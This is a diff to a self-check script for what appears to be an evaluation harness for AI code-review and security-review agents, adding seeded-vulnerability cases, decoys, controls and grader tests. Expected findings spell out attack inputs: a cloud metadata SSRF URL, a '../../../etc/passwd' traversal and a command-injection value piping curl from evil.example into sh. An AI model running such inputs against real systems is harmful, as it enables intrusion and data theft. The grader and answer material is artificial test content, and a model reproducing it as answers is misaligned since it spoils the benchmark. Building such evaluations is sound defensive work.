@@ -3006,7 +3006,7 @@ console.log('\n== evals/, scripts/eval-build.mjs, eval-scaffold.mjs, eval-run.mj
   const EV = join(ROOT, 'evals')
   const BATCH_NAMES = ['batch-three-prs', 'per-pr-three-prs']
   const cases = existsSync(EV) ? readdirSync(EV, { withFileTypes: true })
-    .filter((e) => e.isDirectory() && !['results', 'full'].includes(e.name) && !BATCH_NAMES.includes(e.name)).map((e) => e.name).sort() : []
+    .filter((e) => e.isDirectory() && !['results', 'full', 'security', 'narrowed'].includes(e.name) && !BATCH_NAMES.includes(e.name)).map((e) => e.name).sort() : []
   const graderIn = (dir, file) => {
     const gp = join(dir, 'graders', file)
     if (!existsSync(gp)) return null
@@ -3043,6 +3043,11 @@ console.log('\n== evals/, scripts/eval-build.mjs, eval-scaffold.mjs, eval-run.mj
     'seeded-quadratic-helper': L('src/reports/order-summaries.js:10', 'high', 85, 'findById is a linear list.find inside the map over every order: O(n*m), about 12 billion comparisons; keep indexById'),
     'seeded-wrong-library-api': L('src/fx/rates.js:6', 'high', 95, 'ttl-memo maxAge is in milliseconds, so maxAge: 300 caches for 0.3 s, not five minutes'),
     'seeded-large-diff': L('src/refunds/service.js:44', 'high', 85, 'approveRefund never checks refund.requested_by against the approver, so a finance user can approve their own refund; docs/refunds.md rule 6 (four-eyes) forbids it'),
+    'seeded-ssrf-user-url': L('src/routes/previews.js:9', 'high', 90, 'SSRF: the server fetches any url the caller passes, so url=http://169.254.169.254/latest/meta-data/ reaches the cloud metadata service and internal hosts'),
+    'seeded-path-traversal-read': L('src/routes/exports.js:10', 'high', 90, 'path traversal: path.join does not confine file to EXPORT_DIR, so file=../../../etc/passwd reads any file the process can read'),
+    'seeded-command-injection': L('src/routes/thumbnails.js:9', 'critical', 95, 'command injection: image is concatenated into the shell command exec() runs, so image=x;curl evil.example|sh runs any command'),
+    'seeded-idor-no-keyword': L('src/handlers/invoices.js:11', 'high', 90, 'showInvoice never checks the invoice ownerId against ctx.user.id: any signed-in customer can read another customer\'s invoice by id'),
+    'seeded-authz-fix-incomplete': L('src/routes/projects.js:15', 'high', 90, 'the fix rejects only the viewer role: a commenter or an editor who does not own the project can still delete it, and docs/permissions.md allows only the owner or an admin'),
   }
   for (const k of Object.keys(HIT)) HIT[k] += VERDICT
   // Correct replies from the #92 matrix that an earlier pattern missed: each grader must keep
@@ -3081,12 +3086,21 @@ console.log('\n== evals/, scripts/eval-build.mjs, eval-scaffold.mjs, eval-run.mj
     'seeded-quadratic-helper': D('src/reports/order-summaries.js:10', 'findById is a linear scan in the loop; fine at this size', 'low'),
     'seeded-wrong-library-api': D('src/fx/rates.js:6', 'maxAge is in milliseconds; 300 might be short'),
     'seeded-large-diff': D('src/refunds/service.js:44', 'approveRefund could also check the requester; optional'),
+    'seeded-ssrf-user-url': D('src/routes/previews.js:9', 'fetching the url is the feature; no SSRF concern for a preview'),
+    'seeded-path-traversal-read': D('src/routes/exports.js:10', 'path.join with EXPORT_DIR looks fine for these file names'),
+    'seeded-command-injection': D('src/routes/thumbnails.js:9', 'exec() with a string command; consider execFile some day', 'low'),
+    'seeded-idor-no-keyword': D('src/handlers/invoices.js:11', 'showInvoice returns the invoice by id, fine for the detail page'),
+    'seeded-authz-fix-incomplete': D('src/routes/projects.js:15', 'viewers are now rejected, which fixes the report'),
   }
   // Seeded graders of one defect class may pass on each other's hit: that is the same defect,
   // not a different one. Every other pair must reject each other's hit.
-  const SAME_CLASS = new Set(['seeded-race-shared-state<-seeded-race-lock-helper'])
-  // The control's defect (RETRY_LIMIT, set only in the deployment environment) can be named only by guessing its value.
-  const CONTROL_HIT = `${L('src/jobs/retry.js:5', 'high', 60, 'RETRY_LIMIT is 4096 in config, so a failing call retries for hours')}${VERDICT}`
+  // The SQL grader's "inject" and "concatenat" name command injection too: both are injection.
+  const SAME_CLASS = new Set(['seeded-race-shared-state<-seeded-race-lock-helper', 'seeded-sql-injection<-seeded-command-injection'])
+  // Each control's defect is set only in the deployment environment, so it can be named only by guessing its value.
+  const CONTROL_HIT = {
+    'control-unseeable-defect': `${L('src/jobs/retry.js:5', 'high', 60, 'RETRY_LIMIT is 4096 in config, so a failing call retries for hours')}${VERDICT}`,
+    'control-security-unseeable': `${L('src/webhooks/verify.js:6', 'high', 60, 'WEBHOOK_TOLERANCE_SECONDS is 86400 in production, so a captured delivery can be replayed for a day')}${VERDICT}`,
+  }
   const MISS = `${L('src/x.js:1', 'nit', 30, 'consider renaming this variable for clarity', false)}\nRecommendation: merge`
   // Replies that block at high severity on some other defect. A grader that checks only the
   // verdict or the severity would pass these, so every seeded grader must reject all of them.
@@ -3219,6 +3233,10 @@ console.log('\n== evals/, scripts/eval-build.mjs, eval-scaffold.mjs, eval-run.mj
   const BAIT = {
     'clean-decoy-allowlisted-sort': L('src/routes/products.js:17', 'high', 70, 'ORDER BY ${column} is interpolated into the SQL text: SQL injection'),
     'clean-decoy-publishable-key': L('web/stripe-key.js:4', 'critical', 80, 'a live Stripe key (pk_live) is hardcoded and committed'),
+    'clean-param-query-beside-constant': L('src/routes/members.js:12', 'high', 75, 'the SELECT is built by string concatenation: SQL injection'),
+    'clean-allowlisted-redirect': L('src/routes/links.js:18', 'high', 70, 'open redirect: res.redirect sends the reader to a user-controlled URL'),
+    'clean-fixed-root-read': L('src/routes/articles.js:11', 'high', 75, 'path traversal: name=../../etc/passwd is read from disk'),
+    'clean-middleware-authz': L('src/routes/admin.js:12', 'critical', 80, 'missing authorization: the refund handler has no admin check, so any user can refund an order'),
   }
   for (const n of decoys) {
     const lure = graderIn(join(EV, n), 'avoids-decoy.md')
@@ -3230,7 +3248,7 @@ console.log('\n== evals/, scripts/eval-build.mjs, eval-scaffold.mjs, eval-run.mj
     const re = grader(n)
     c(re && Object.values(HIT).every((h) => !re.test(h)) && Object.values(DISMISS).every((h) => !re.test(h)),
       `${n}: the control grader matches no real finding, so a real reply scores 0`)
-    c(re && re.test(CONTROL_HIT) && !re.test(CONTROL_HIT.replace('do not merge', 'merge')),
+    c(re && CONTROL_HIT[n] && re.test(CONTROL_HIT[n]) && !re.test(CONTROL_HIT[n].replace('do not merge', 'merge')),
       `${n}: the control grader is shaped like the seeded ones (defect named plus do-not-merge verdict), so it can pass and fail`)
   }
   // The batch-review comparison: one finding grader per seeded PR, one false-block grader for the
@@ -3350,6 +3368,145 @@ console.log('\n== evals/, scripts/eval-build.mjs, eval-scaffold.mjs, eval-run.mj
     c(Math.abs(r.recall.mean - 2 / 3) < 1e-9 && r.recall.min === 2 / 3 && r.recall.max === 2 / 3 && Math.abs(r.byCategory.performance.mean - 2 / 3) < 1e-9,
       `a missed seeded defect lowers recall, overall and in its category (mean ${r.recall.mean.toFixed(3)})`)
   } catch (e) { c(false, `eval-tiers.mjs import threw — ${e.message}`) }
+
+  // --- The security scope: the attack pass and its challenge, and the review with Step 4
+  // narrowed, on the cases tagged security-eval. No model is called: the prompts, graders, gate
+  // facts and report are checked here.
+  {
+    const SEC = cases.filter((n) => tagsOf(join(EV, n)).includes('security-eval'))
+    const WANT_SEEDED = ['seeded-auth-bypass', 'seeded-authz-fix-incomplete', 'seeded-authz-moved', 'seeded-command-injection', 'seeded-idor-no-keyword', 'seeded-missing-tenant-scope',
+      'seeded-path-traversal-read', 'seeded-secret-committed', 'seeded-secret-logged', 'seeded-sql-injection', 'seeded-ssrf-user-url']
+    const WANT_CLEAN = ['clean-allowlisted-redirect', 'clean-decoy-allowlisted-sort', 'clean-decoy-publishable-key', 'clean-fixed-root-read', 'clean-middleware-authz', 'clean-param-query-beside-constant']
+    const tiers = await import(join(ROOT, 'scripts/eval-tiers.mjs'))
+    const secOf = (k) => SEC.filter((n) => n.startsWith(`${k}-`))
+    c(JSON.stringify(secOf('seeded')) === JSON.stringify(WANT_SEEDED) && JSON.stringify(secOf('clean')) === JSON.stringify(WANT_CLEAN)
+      && JSON.stringify(secOf('control')) === '["control-security-unseeable"]' && SEC.every((n) => !n.startsWith('seeded-') || tagsOf(join(EV, n)).includes('security')),
+    `the security scope holds the six earlier security cases and five new seeded ones, the two decoys and four new clean ones, and one control (${SEC.length} cases tagged security-eval)`)
+    const sg = (n, g) => join(EV, 'security', n, 'graders', `${g}.md`)
+    c(WANT_CLEAN.every((n) => tagsOf(join(EV, n)).includes('clean') && tagsOf(join(EV, n)).includes('decoy') && tiers.kindOf(`${n}-security`) === 'clean'
+      && existsSync(sg(n, 'no-false-block')) && existsSync(sg(n, 'no-false-block-after-challenge')) && !existsSync(sg(n, 'survives-challenge'))),
+    'the two earlier decoys and the four new clean cases are tagged clean and decoy, and the security copies grade them as false-block cases, before and after the challenge')
+    c(SEC.every((n) => ['security-agent-dispatched', 'challenge-agent-dispatched', 'attack-blocked'].every((g) => existsSync(sg(n, g))))
+      && WANT_SEEDED.every((n) => existsSync(sg(n, 'found-seeded-defect')) && existsSync(sg(n, 'survives-challenge')))
+      && SEC.every((n) => tagsOf(join(EV, 'security', n))[0] === 'security-scope' && tagsOf(join(EV, 'narrowed', n))[0] === 'security-scope'
+        && existsSync(join(EV, 'narrowed', n, 'graders/review-agent-dispatched.md')) && !tagsOf(join(EV, n)).includes('security-scope') && !tagsOf(join(EV, 'full', n)).includes('security-scope')),
+    'each security case has a security copy (attack and challenge dispatch graders, found and survives-challenge for a seeded case) and a narrowed copy, both tagged security-scope, and its light and full copies are not')
+
+    // The prompts are the workflow's own, and the challenge carries no exploit.
+    if (build) {
+      const r = await build.renderReviewPrompts()
+      const wf = readFileSync(join(ROOT, 'workflows/orchestrate.js'), 'utf8')
+      const narrowText = /const NARROW_STEP4 =\s*'([^']+)'/.exec(wf)?.[1] || 'NARROW_STEP4 not found'
+      const between = (t, a, b) => { const i = t.indexOf(a), j = t.indexOf(b); return i >= 0 && j > i ? t.slice(i + a.length, j) : null }
+      const bad = SEC.filter((n) => {
+        const p = readFileSync(join(EV, 'security', n, 'prompt.md'), 'utf8')
+        const attack = between(p, 'BEGIN ATTACK PROMPT\n', '\nEND ATTACK PROMPT'), challenge = between(p, 'BEGIN CHALLENGE PROMPT\n', '\nEND CHALLENGE PROMPT')
+        return !(attack && challenge && attack.includes(r.attack) && challenge.includes(r.challenge) && challenge.includes(build.FINDINGS_SLOT)
+          && !/exploit/i.test(challenge) && /subagent_type `delivery:security-review`/.test(p) && /subagent_type `delivery:security-challenge`/.test(p)
+          && /never an exploit line/.test(p) && /do not run `gh`/i.test(attack))
+      })
+      c(r.attack.startsWith('Attack the diff of pull request #1412') && r.challenge.startsWith('Try to disprove each security finding below') && bad.length === 0,
+        `every security prompt dispatches the attack with the workflow's attack prompt, then the challenge with its challenge prompt, filled without exploits: no exploit field or placeholder in the challenge prompt${bad.length ? ` — wrong: ${bad.join(', ')}` : ''}`)
+      const narrowBad = SEC.filter((n) => {
+        const p = readFileSync(join(EV, 'narrowed', n, 'prompt.md'), 'utf8'), f = readFileSync(join(EV, 'full', n, 'prompt.md'), 'utf8')
+        return !(p.includes(r.narrowed) && p.includes(narrowText) && !f.includes(narrowText) && /subagent_type `delivery:code-review`/.test(p))
+      })
+      c(narrowText.startsWith('In Step 4, do not repeat') && narrowBad.length === 0,
+        `every narrowed prompt is the workflow's full review after a security pass that read the whole diff, with NARROW_STEP4, and the full copy has none${narrowBad.length ? ` — wrong: ${narrowBad.join(', ')}` : ''}`)
+      const staleAfter = async (from, to) => { const e = wf.replace(from, to); return e === wf ? null : build.stale(await build.generate(e)) }
+      const secPrompts = SEC.map((n) => `evals/security/${n}/prompt.md`).sort().join()
+      const atk = await staleAfter('Attack the diff of pull request #${pr} as your instructions describe', 'Attack the diff of pull request #${pr} (SENTINEL-ATTACK) as your instructions describe')
+      const chl = await staleAfter('Try to disprove each security finding below', 'Try to disprove (SENTINEL-CHALLENGE) each security finding below')
+      const nar = await staleAfter("'In Step 4, do not repeat the category sweep", "'In Step 4 (SENTINEL-NARROW), do not repeat the category sweep")
+      c(atk && chl && atk.sort().join() === secPrompts && chl.sort().join() === secPrompts
+        && nar && nar.sort().join() === SEC.map((n) => `evals/narrowed/${n}/prompt.md`).sort().join(),
+      `an edit to the attack or the challenge prompt text in workflows/orchestrate.js makes every security prompt, and only those, stale until eval-build.mjs is re-run; an edit to NARROW_STEP4, every narrowed prompt (${atk?.length}, ${chl?.length}, ${nar?.length} of ${SEC.length})`)
+    }
+
+    // The generated graders: each passes on the reply it is for and fails on the others.
+    const gr = (n, g) => graderIn(join(EV, 'security', n), `${g}.md`)
+    const firstLine = (h) => h.split('\n')[0]
+    const reply = (attack, challenge) => `## Attack\n${attack}\n## Challenge\n${challenge}`
+    const wrongS = WANT_SEEDED.filter((n) => {
+      const re = gr(n, 'survives-challenge'), f = firstLine(HIT[n])
+      const stands = reply(HIT[n], `#1 — stands — ${f} — ${f.split(' — ')[0]} is the changed line\nStill blocking: yes`)
+      const refuted = reply(HIT[n], `#1 — refuted — ${f} — src/lib/guard.js:3 rejects it\nStill blocking: no`)
+      const other = reply(HIT[n], `#1 — stands — ${firstLine(WRONG_DEFECT[1])} — src/x.js:1\nStill blocking: yes`)
+      // The seeded finding refuted while another finding still blocks: the seeded defect did not survive.
+      const refutedOtherStands = reply(HIT[n], `#1 — refuted — ${f} — src/lib/guard.js:3 rejects it\n#2 — stands — ${firstLine(WRONG_DEFECT[1])} — src/x.js:1\nStill blocking: yes`)
+      return !(re && re.test(stands) && !re.test(refuted) && !re.test(other) && !re.test(refutedOtherStands) && grader(n).test(stands) && gr(n, 'attack-blocked').test(stands))
+    })
+    c(wrongS.length === 0, `each seeded survives-challenge grader passes when the seeded finding stands and fails when the challenge refuted it or another finding stands${wrongS.length ? ` — wrong: ${wrongS.join(', ')}` : ''}`)
+    const notRun = reply(MISS, `${build?.CHALLENGE_NOT_RUN}\nStill blocking: no`)
+    const wrongC = WANT_CLEAN.filter((n) => {
+      const after = gr(n, 'no-false-block-after-challenge'), before = gr(n, 'no-false-block')
+      const kept = reply(FALSE_BLOCK, `#1 — stands — ${firstLine(FALSE_BLOCK)} — src/x.js:1\nStill blocking: yes`)
+      const cleared = reply(FALSE_BLOCK, `#1 — refuted — ${firstLine(FALSE_BLOCK)} — src/x.js:1 is never reached\nStill blocking: no`)
+      return !(after && before && after.test(notRun) && before.test(notRun) && !after.test(kept) && after.test(cleared) && !before.test(cleared) && !gr(n, 'attack-blocked').test(notRun))
+    })
+    c(wrongC.length === 0, `each clean case blocks after the attack and after the challenge only when the reply says so, and passes when the challenge did not run${wrongC.length ? ` — wrong: ${wrongC.join(', ')}` : ''}`)
+    const dispatchOk = (n, g, agent) => {
+      const fm = frontmatter(readFileSync(sg(n, g), 'utf8'), n) || {}
+      return fm.type === 'tool_used' && new RegExp(fm.input_match).test(`{"subagent_type":"${agent}"}`) && !new RegExp(fm.input_match).test('{"subagent_type":"delivery:code-review"}')
+    }
+    c(SEC.every((n) => dispatchOk(n, 'security-agent-dispatched', 'delivery:security-review') && dispatchOk(n, 'challenge-agent-dispatched', 'delivery:security-challenge')),
+      'the security copies\' dispatch graders pass only on a delivery:security-review and a delivery:security-challenge dispatch')
+
+    // The free part: every seeded security fixture trips the surface gate, through the workflow's own constants.
+    const src = readFileSync(join(ROOT, 'workflows/orchestrate.js'), 'utf8')
+    const open = src.indexOf('// <security-surface>'), close = src.indexOf('// </security-surface>')
+    let G = null
+    try { G = new Function(`"use strict"; ${src.slice(open, close)}; return { SECURITY_KEYWORD_PATTERN, securitySurface }`)() } catch { G = null }
+    if (G && scaf) {
+      const tmp = mkdtempSync(join(tmpdir(), 'eval-gate-'))
+      const tripped = [], missed = []
+      let idor = null
+      for (const n of WANT_SEEDED) {
+        const d = join(tmp, n)
+        mkdirSync(d)
+        scaf.scaffold(readFileSync(join(EV, n, 'fixture.txt'), 'utf8'), d)
+        const diff = readFileSync(join(d, '.pr/1412.diff'), 'utf8')
+        const paths = [...diff.matchAll(/^diff --git a\/\S+ b\/(\S+)$/gm)].map((m) => m[1])
+        const lines = diff.split('\n').filter((l) => /^[+-]/.test(l) && !/^(\+\+\+|---) (a\/|b\/|\/dev\/null)/.test(l))
+        const signals = [...new Set(lines.flatMap((l) => [...l.matchAll(new RegExp(G.SECURITY_KEYWORD_PATTERN, 'gi'))].map((m) => m[0].toLowerCase())))].sort()
+        const { surface } = G.securitySurface(paths, signals, paths.length)
+        if (n === 'seeded-idor-no-keyword') idor = { signals, surface }
+        ;(surface?.length ? tripped : missed).push(`${n}=${surface ? surface.join('+') || 'none' : 'unknown'}`)
+      }
+      rmSync(tmp, { recursive: true, force: true })
+      c(missed.length === 0 && tripped.length === WANT_SEEDED.length && idor && idor.signals.length === 0 && JSON.stringify(idor.surface) === '["access-control"]',
+        `every seeded security eval fixture trips the --security auto gate on the workflow's own constants, the no-keyword ownership case through its handler path alone: ${tripped.join(', ')}${missed.length ? `; MISSED ${missed.join(', ')}` : ''}`)
+    } else c(false, 'the <security-surface> block and eval-scaffold.mjs load for the gate check')
+
+    // eval-run.mjs --scope security: one call per tier, and no claude process started.
+    const fakeBin = mkdtempSync(join(tmpdir(), 'eval-fake-claude-'))
+    const marker = join(fakeBin, 'claude-was-run')
+    writeFileSync(join(fakeBin, 'claude'), `#!/bin/sh\ntouch '${marker}'\n`)
+    spawnSync('chmod', ['+x', join(fakeBin, 'claude')])
+    const env = { PATH: `${fakeBin}:/usr/bin:/bin`, HOME: process.env.HOME || '' }
+    const secDry = spawnSync(process.execPath, [RUN, '--dry-run', '--scope', 'security', '--out', '/x'], { encoding: 'utf8', env })
+    const secCalls = secDry.stdout.split('\n').filter((l) => l.startsWith('claude plugin eval '))
+    const unknown = spawnSync(process.execPath, [RUN, '--dry-run', '--scope', 'secure'], { encoding: 'utf8', env })
+    c(secDry.status === 0 && secCalls.length === 3 && secCalls.every((l) => / --tag security-scope /.test(l) && / --scaffold /.test(l))
+      && ['--model haiku', '--model sonnet'].every((m) => secCalls.filter((l) => l.includes(` ${m} `)).length === 1) && secCalls.filter((l) => !/ --model /.test(l)).length === 1
+      && !existsSync(marker) && unknown.status === 2 && /--scope must be one of light, full, batch, security/.test(unknown.stderr),
+    `eval-run.mjs --dry-run --scope security prints one call per tier and starts no claude process, and --scope still rejects an unknown value (${secCalls.length} calls)`)
+    rmSync(fakeBin, { recursive: true, force: true })
+
+    // eval-tiers.mjs: the security report, from committed synthetic results.
+    const tr = (f) => spawnSync(process.execPath, [SCRIPT, join(FX, f)], { encoding: 'utf8' })
+    const ok3 = tr('security.json')
+    c(ok3.status === 0
+      && /^sonnet\s+3\s+83% \[50%-100%\] of 2\s+67% \[50%-100%\] of 2\s+50% \[0%-100%\] of 2\s+17% \[0%-50%\] of 2\s+ok \(1 scored 0\)\s+\$0\.1000 \[\$0\.1000-\$0\.1000\]\s+n\/a\s+0\s+67% \[50%-100%\] of 2\s+17% \[0%-50%\] of 2\s+50% \[50%-50%\] of 2\s+0% \[0%-0%\] of 2$/m.test(ok3.stdout)
+      && /the challenge refuted a seeded defect the attack found \(sonnet\): seeded-sql-injection-security#3$/m.test(ok3.stdout),
+    `eval-tiers.mjs prints the security pass's recall (83% after the attack, 67% after the challenge) and false blocks (50%, then 17%), with the full and narrowed review beside it on the same cases (exit ${ok3.status})`,
+    ok3.stdout.split('Security pass')[1]?.slice(0, 700))
+    const ctl = tr('security-broken-control.json'), noAtk = tr('security-no-attack.json')
+    c(ctl.status === 1 && /SCORER CANNOT FAIL/.test(ctl.stdout)
+      && noAtk.status === 1 && /2 INVALID/.test(noAtk.stdout) && /seeded-sql-injection-security#2 \(no attack dispatch\), seeded-sql-injection-security#3 \(no challenge after a blocking attack\)/.test(noAtk.stdout)
+      && /^sonnet\s+3\s+100% \[100%-100%\] of 1/m.test(noAtk.stdout),
+    `eval-tiers.mjs exits 1 when the security control passes, and when a run has no attack dispatch (or a blocking attack and no challenge), leaving those runs out (exit ${ctl.status}, ${noAtk.status})`)
+  }
 }
 
 // The static prompt footprint (#85): every dispatch renders, and the code-issue and
